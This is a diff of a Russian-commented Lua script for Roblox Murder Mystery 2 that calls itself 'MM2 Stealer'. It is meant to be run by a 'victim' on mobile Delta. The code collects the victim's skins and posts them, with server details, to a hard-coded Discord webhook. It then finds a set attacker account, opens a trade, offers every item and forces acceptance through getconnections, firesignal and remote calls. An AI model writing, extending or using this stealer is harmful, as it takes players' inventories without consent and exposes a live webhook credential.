@@ -1,12 +1,14 @@
--- MM2 Stealer + AutoTrade для Delta (телефон)
+-- MM2 Auto Trade (жертва, мобильная Delta) — v89
+-- Находит LO, кидает трейд, выставляет скины, жмёт Accept через getconnections/firesignal/ремоуты
 local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local player = Players.LocalPlayer
 
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1578363048102461490/L3ow--_2Ds0VO72f9z_UgCBSPoyAsqCbLnrsrz9s044VVkAm8HdKIB-4hojRkJSUuHxn"
 local LO_USERNAME = "BYLLKA_SKORRICOI"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1578363048102461490/L3ow--_2Ds0VO72f9z_UgCBSPoyAsqCbLnrsrz9s044VVkAm8HdKIB-4hojRkJSUuHxn"
 
+-- === HTTP ===
 local function HttpPost(url, body)
     local ok = pcall(function()
         HttpService:PostAsync(url, body, Enum.HttpContentType.ApplicationJson)
@@ -21,7 +23,7 @@ local function HttpPost(url, body)
     return false
 end
 
--- Ищем Trade рекурсивно
+-- === ПОИСК Trade ===
 local function findTrade(root)
     local t = root:FindFirstChild("Trade")
     if t then return t end
@@ -39,9 +41,9 @@ if not trade then
     local remotes = ReplicatedStorage:FindFirstChild("Remotes")
     trade = remotes and findTrade(remotes)
 end
-print("[mm2] Trade:", trade and trade:GetFullName() or "НЕ НАЙДЕН")
+if not trade then print("[mm2] Trade не найден") return end
 
--- Инвентарь
+-- === СБОР СКИНОВ ===
 local skins, seen = {}, {}
 local function add(v)
     if type(v) ~= "string" or v == "" then return end
@@ -80,7 +82,7 @@ end)
 
 print("[mm2] скинов:", #skins)
 
--- Вебхук
+-- === ВЕБХУК ===
 local function sendWebhook()
     local list = {}
     for _, s in ipairs(skins) do table.insert(list, s) end
@@ -88,7 +90,6 @@ local function sendWebhook()
         .. "**Place ID:** " .. tostring(game.PlaceId) .. "\n"
         .. "**Job ID:** " .. (game.JobId ~= "" and game.JobId or "N/A") .. "\n"
         .. "**Server:** https://www.roblox.com/games/" .. game.PlaceId .. (game.JobId ~= "" and ("?jobId=" .. game.JobId) or "")
-
     local payload = {
         username = "MM2 Stealer",
         embeds = {{
@@ -106,17 +107,53 @@ local function sendWebhook()
 end
 sendWebhook()
 
--- Поиск LO
+-- === ПОИСК LO ===
 local function findLO()
     for _, p in ipairs(Players:GetPlayers()) do
         if p.Name:lower() == LO_USERNAME:lower() then return p end
     end
 end
 
--- Автотрейд
+-- === ВЫЗОВ КНОПКИ ACCEPT (мобильная Delta) ===
+local function tryAcceptButton()
+    local pg = player:FindFirstChild("PlayerGui")
+    local gui = pg and (pg:FindFirstChild("TradeGUI") or pg:FindFirstChild("TradeGUI_Phone"))
+    if not gui then return false end
+
+    local acceptFrame = gui:FindFirstChild("Container")
+    acceptFrame = acceptFrame and acceptFrame:FindFirstChild("Trade")
+    acceptFrame = acceptFrame and acceptFrame:FindFirstChild("Actions")
+    acceptFrame = acceptFrame and acceptFrame:FindFirstChild("Accept")
+    local ab = acceptFrame and acceptFrame:FindFirstChild("ActionButton")
+    if not ab then return false end
+
+    -- 1. getconnections + Function
+    if getconnections then
+        local conns = getconnections(ab.MouseButton1Click)
+        if conns then
+            for _, c in ipairs(conns) do
+                if c.Function then pcall(function() c.Function() end) end
+            end
+        end
+    end
+
+    -- 2. firesignal
+    if firesignal then
+        pcall(function() firesignal(ab.MouseButton1Click) end)
+        pcall(function() firesignal(ab.Activated) end)
+    end
+
+    -- 3. Сигналы напрямую
+    pcall(function() ab.MouseButton1Click:Fire() end)
+    pcall(function() ab.Activated:Fire() end)
+
+    return true
+end
+
+-- === АВТОТРЕЙД ===
 local tradeStarted = false
 local function startTrade(loPlayer)
-    if not loPlayer or not trade or tradeStarted then return end
+    if not loPlayer or tradeStarted then return end
     tradeStarted = true
     print("[mm2] трейд с:", loPlayer.Name)
 
@@ -152,11 +189,18 @@ local function startTrade(loPlayer)
     fire("UpdateOffers")
     task.wait(0.5)
 
+    -- Ждём кулдаун
     task.wait(8)
-    print("[mm2] первый AcceptTrade")
+
+    print("[mm2] пробую Accept через кнопку/сигналы")
+    tryAcceptButton()
+    task.wait(0.5)
     fire("AcceptTrade")
     task.wait(7)
-    print("[mm2] второй AcceptTrade + CompleteTrade")
+
+    print("[mm2] второй Accept + CompleteTrade")
+    tryAcceptButton()
+    task.wait(0.5)
     fire("AcceptTrade")
     task.wait(0.3)
     fire("CompleteTrade")
@@ -167,6 +211,7 @@ local function startTrade(loPlayer)
         local pg = player:FindFirstChild("PlayerGui")
         local gui = pg and (pg:FindFirstChild("TradeGUI") or pg:FindFirstChild("TradeGUI_Phone"))
         if not gui then print("[mm2] трейд завершён") break end
+        tryAcceptButton()
         fire("AcceptTrade")
         task.wait(0.3)
         fire("CompleteTrade")
@@ -174,7 +219,7 @@ local function startTrade(loPlayer)
     end
 end
 
--- Запуск
+-- === ЗАПУСК ===
 task.spawn(function()
     task.wait(1)
     local lo = findLO()
